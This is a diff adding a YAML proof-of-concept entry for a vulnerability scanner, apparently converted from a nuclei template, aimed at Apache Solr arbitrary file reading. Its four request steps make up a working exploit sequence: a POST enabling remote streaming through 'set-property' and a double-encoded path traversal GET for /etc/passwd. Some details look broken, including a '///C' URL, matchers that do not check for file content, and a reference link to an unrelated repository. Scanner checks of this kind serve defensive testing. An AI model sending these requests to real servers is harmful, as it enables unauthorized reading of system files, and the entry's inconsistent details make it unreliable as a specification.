@@ -1,0 +1,98 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0475
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /solr/admin/cores?indexInfo=false&wt=json
+    Headers: 'Content-Type: application/json'
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第 1 步（来自 nuclei 模板 raw 请求，已去掉 Host/Content-Length 等由引擎自动处理的头）
+    ExecuteCondition: ""
+  - Method: POST
+    Url: /solr/
+    Headers: ""
+    PostData: '{"set-property":{"requestDispatcher.requestParsers.enableRemoteStreaming":true}}'
+    AdditionalParams: ""
+    Remark: 第 2 步（来自 nuclei 模板 raw 请求，已去掉 Host/Content-Length 等由引擎自动处理的头）
+    ExecuteCondition: ""
+  - Method: GET
+    Url: /test/pathtraversal/master/..%252f..%252f..%252f..%252f../etc/passwd
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第 3 步（来自 nuclei 模板 raw 请求，已去掉 Host/Content-Length 等由引擎自动处理的头）
+    ExecuteCondition: ""
+  - Method: POST
+    Url: ///C
+    Headers: ""
+    PostData: '{"set-property":{"requestDispatcher.requestParsers.enableRemoteStreaming":true}}'
+    AdditionalParams: ""
+    Remark: 第 4 步（来自 nuclei 模板 raw 请求，已去掉 Host/Content-Length 等由引擎自动处理的头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: status
+    ResponseIndex: 3
+    Target: ""
+    Condition: equals
+    Content: "200"
+    Logic: ""
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: 3
+    Target: body
+    Condition: contains
+    Content: responseHeader
+    Logic: and
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 70
+Author: TestSecScan
+CweId: CWE-74
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - java
+Tech:
+  - solr
+Tags:
+  - path-traversal
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Apache Solr Arbitrary file reading
+    Description: |-
+      Arbitrary file read
+      来自原模板的 matchers，已按本引擎的判定语法逐条映射（matchers-condition 映射为规则链的 and/or）。
+    Solution: 升级到厂商修复版本，并按公告加固配置。
+    AffectedProducts: Solr
+  en:
+    Name: Apache Solr Arbitrary file reading
+    Description: |-
+      Arbitrary file read
+      Matchers from the original template, mapped item by item into this engine's judgment syntax (matchers-condition mapped to the and/or of the rule chain).
+    Solution: Upgrade to the vendor's fixed version and harden the configuration according to the advisory.
+    AffectedProducts: Solr
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dwisiswant0/next-16.2.4-pocs
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 4
+SearchText: ""
+Hash: ""
+Vip: 0
